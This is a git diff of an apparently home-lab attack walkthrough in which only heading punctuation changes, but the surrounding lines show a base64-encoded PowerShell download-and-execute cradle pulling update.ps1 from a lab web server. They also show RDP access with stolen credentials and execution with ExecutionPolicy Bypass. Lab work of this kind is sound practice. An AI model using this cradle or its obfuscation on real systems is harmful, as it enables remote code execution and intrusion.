@@ -67,7 +67,7 @@ python3 -m http.server 8080
 
 <br><br>
 
-### Encode the command
+### Encode the Command:
  Encode the command that will be run on the victim machine to somewhat disguise the command from first glance like a real attacker:
 ```bash
 echo -n "IEX (New-Object Net.WebClient).DownloadString('http://192.168.20.12:8080/update.ps1')" | iconv -t UTF-16LE | base64 -w 0; echo
@@ -87,7 +87,7 @@ echo -n "IEX (New-Object Net.WebClient).DownloadString('http://192.168.20.12:808
 
 <br><br>
 
-### RDP into the Victim Machine
+### RDP into the Victim Machine:
 
 * Use the exploited credentials to RDP into the machine in Kali Linux Command Prompt:
 ```
@@ -112,7 +112,7 @@ xfreerdp3 /v:<Victim_IP> /u:<Victim Account Name> /cert:ignore +clipboard
 
 <br><br>
 
-### Open Command Prompt on Remote Window
+### Open Command Prompt on Remote Window:
 Open Command Prompt on the remote window Windows 10 UI, and run the script:
 ```
 powershell.exe -NoProfile -ExecutionPolicy Bypass -NoExit -EncodedCommand <Encoded Base64 String>
